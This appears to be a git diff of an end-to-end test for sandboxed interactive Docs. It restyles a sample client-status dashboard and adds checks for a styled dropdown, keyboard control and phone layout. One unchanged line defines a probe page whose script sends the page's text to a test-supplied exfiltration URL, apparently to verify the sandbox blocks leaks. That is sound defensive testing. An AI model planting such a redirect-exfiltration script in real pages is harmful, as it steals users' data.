@@ -5,25 +5,22 @@ import { test } from "../harness.mjs";
 
 // Use the same publisher and renderer as the agent, with this run's local database and blobs.
 function publish(t, actor, exfilUrl) {
-  const html = `<!doctype html><html lang="en"><head><style>
-    body{margin:0;background:#f6f7f9;color:#182033;font:16px system-ui}
-    main{max-width:940px;margin:8vh auto;padding:0 28px}h1{font-size:34px;letter-spacing:-1px;margin:0 0 8px}
-    p{margin:0;color:#576071}header{display:flex;justify-content:space-between;align-items:end;gap:16px;flex-wrap:wrap}
-    label{font-size:14px;color:#535e71}select{font:inherit;font-weight:500;color:#182033;padding:10px;margin-left:10px;min-width:158px;background:white;border:1px solid #bec5cf;border-radius:8px}
-    table{width:100%;margin:30px 0;border-spacing:0;background:white;border:1px solid #dce1e8;border-radius:12px}
-    td,th{text-align:left;padding:22px;border-bottom:1px solid #e6e9f0}th{font-size:14px;color:#576071}
-    td:first-child{font-weight:600}tr:last-child td{border:0}progress{accent-color:#1029d6;width:80px;margin-right:12px}
-    td:nth-child(2){color:#167055}tr:first-child td:nth-child(2){color:#a65a10}
-    </style></head><body><main><header><div><h1>Client status</h1><p>Delivery review · Week 51</p></div>
-    <label>Client<select><option>All clients</option><option>Studio A</option><option>Studio B</option><option>Studio C</option></select></label></header>
-    <table><thead><tr><th>Client</th><th>Status</th><th>Progress</th><th>Next step</th></tr></thead><tbody>
-    <tr><td>Studio A</td><td>At risk</td><td><progress value="48" max="100"></progress>48%</td><td>Confirm revised scope</td></tr>
-    <tr><td>Studio B</td><td>On track</td><td><progress value="82" max="100"></progress>82%</td><td>Review launch plan</td></tr>
-    <tr><td>Studio C</td><td>Complete</td><td><progress value="100" max="100"></progress>100%</td><td>Send final handoff</td></tr>
-    </tbody></table></main><script>
-    document.querySelector('select').onchange = event => {
-      for(const row of document.querySelectorAll('tbody tr')) row.hidden = event.target.selectedIndex > 0 && row.cells[0].textContent !== event.target.value;
-    };
+  const row = (client, tone, status, progress, next) => `<tr><td>${client}</td><td><span class="waka-badge waka-badge-${tone}"><i class="waka-dot"></i>${status}</span></td>
+    <td><div class="waka-progress"><div class="waka-progress-bar" style="width:${progress}%"></div></div></td><td class="num">${progress}%</td><td>${next}</td></tr>`;
+  const html = `<!doctype html><html lang="en"><head><meta name="viewport" content="width=device-width"><title>Client status</title></head><body><main class="waka-doc">
+    <header class="waka-header"><div><h1>Client status</h1><p>Delivery review · Week 51</p></div></header>
+    <section class="waka-grid cols-3"><div class="waka-kpi">Active clients<div class="waka-kpi-value">3</div></div>
+    <div class="waka-kpi">Average progress<div class="waka-kpi-value">77%</div></div><div class="waka-kpi">At risk<div class="waka-kpi-value">1</div></div></section>
+    <div class="waka-toolbar"><label>Client<select><option>All clients</option><option>Studio A</option><option>Studio B</option><option>Studio C</option></select></label>
+    <button type="button" class="waka-btn waka-btn-ghost">Reset</button></div>
+    <div class="waka-table-wrap"><table class="waka-table"><thead><tr><th>Client</th><th>Status</th><th>Progress</th><th class="num">Done</th><th>Next step</th></tr></thead><tbody>
+    ${row("Studio A", "warning", "At risk", 48, "Confirm revised scope")}${row("Studio B", "success", "On track", 82, "Review launch plan")}${row("Studio C", "neutral", "Complete", 100, "Send final handoff")}
+    </tbody></table></div></main><script>
+    const client = document.querySelector('select');
+    client.addEventListener('change', () => {
+      for (const row of document.querySelectorAll('tbody tr')) row.hidden = client.selectedIndex > 0 && row.cells[0].textContent !== client.value;
+    });
+    document.querySelector('.waka-btn').onclick = () => { client.value = 'All clients'; client.dispatchEvent(new Event('change')); };
     </script></body></html>`;
   const markdown = "# Delivery plan\n\n```mermaid\nflowchart LR\n  Review --> Launch\n```\n\n```js\nconst ready = true;\n```";
   const hostileHtml = `<!doctype html><html lang="en"><head><meta charset="utf-8"><title>Probe</title></head><body><p>TOP_SECRET_MARKER</p><script>window.location.href = ${JSON.stringify(exfilUrl)} + "?d=" + encodeURIComponent(document.body.innerText);</script></body></html>`;
@@ -73,9 +70,46 @@ test("specific Docs isolate interactive filters, sharing and Markdown downloads"
   }), false);
   t.assert.equal(await frame.locator("tbody tr:visible").count(), 3);
   await t.screenshot(page, "interactive-doc-all", { caption: "Only the creator and admins can open this dashboard. All three clients are visible." });
-  await frame.getByRole("combobox").selectOption({ label: "Studio B" });
-  t.assert.equal(await frame.locator("tbody tr:visible").count(), 1);
+  // The UI kit replaces the native select with a menu that drives the author's own change listener.
+  const trigger = frame.getByRole("combobox", { name: "Client" }), menu = frame.locator(".waka-select-menu"), rows = frame.locator("tbody tr:visible");
+  const shows = async (label, count) => {
+    t.assert.equal((await trigger.innerText()).trim(), label);
+    t.assert.equal(await trigger.getAttribute("aria-expanded"), "false");
+    t.assert.equal(await menu.isVisible(), false);
+    t.assert.equal(await rows.count(), count);
+  };
+  t.assert.equal(await trigger.evaluate((node) => node.className), "waka-select-trigger");
+  t.assert.equal(await frame.locator("select").evaluate((node) => getComputedStyle(node).opacity), "0");
+  await trigger.click();
+  await menu.waitFor();
+  t.assert.equal(await menu.getByRole("option").count(), 4);
+  await t.screenshot(page, "interactive-doc-menu", { caption: "The client dropdown opens as a styled menu inside the sandboxed Doc." });
+  await page.keyboard.press("Escape");
+  await shows("All clients", 3);
+  await trigger.click();
+  await frame.getByRole("heading", { name: "Client status" }).click();
+  await shows("All clients", 3);
+  await trigger.press("ArrowDown");
+  await page.keyboard.press("End");
+  await page.keyboard.press("Space");
+  await shows("Studio C", 1);
+  await frame.getByRole("button", { name: "Reset" }).click();
+  await shows("All clients", 3);
+  await trigger.click();
+  await menu.getByRole("option", { name: "Studio B" }).click();
+  await shows("Studio B", 1);
   await t.screenshot(page, "interactive-doc-filtered", { caption: "The sandboxed dropdown filters the table to Studio B." });
+  const phone = await t.page(owner, { viewport: { width: 375, height: 812 } });
+  await phone.goto("/p/" + id);
+  const small = phone.frameLocator("iframe");
+  await small.getByRole("combobox", { name: "Client" }).click();
+  const box = await small.locator(".waka-select-menu").evaluate((node) => ({ left: node.getBoundingClientRect().left, right: node.getBoundingClientRect().right, page: document.documentElement.scrollWidth, view: innerWidth }));
+  t.assert.ok(box.left >= 0 && box.right <= box.view && box.page <= box.view, JSON.stringify(box));
+  await t.screenshot(phone, "interactive-doc-phone", { caption: "On a phone the cards stack and the menu stays inside the screen." });
+  await small.getByRole("option", { name: "Studio A" }).click();
+  t.assert.equal(await small.locator("tbody tr:visible").count(), 1);
+  t.assert.deepEqual(phone.errors.filter(msg => !msg.includes("Permissions policy violation")), []);
+  await phone.close();
   await page.getByRole("button", { name: "Share", exact: true }).click();
   const dialog = page.getByRole("dialog");
   const alex = dialog.getByRole("checkbox", { name: /Alex Chen/ });
@@ -149,4 +183,4 @@ test("specific Docs isolate interactive filters, sharing and Markdown downloads"
   } finally {
     collector.close();
   }
-}, { timeout: 150000 });
+}, { timeout: 240000 });
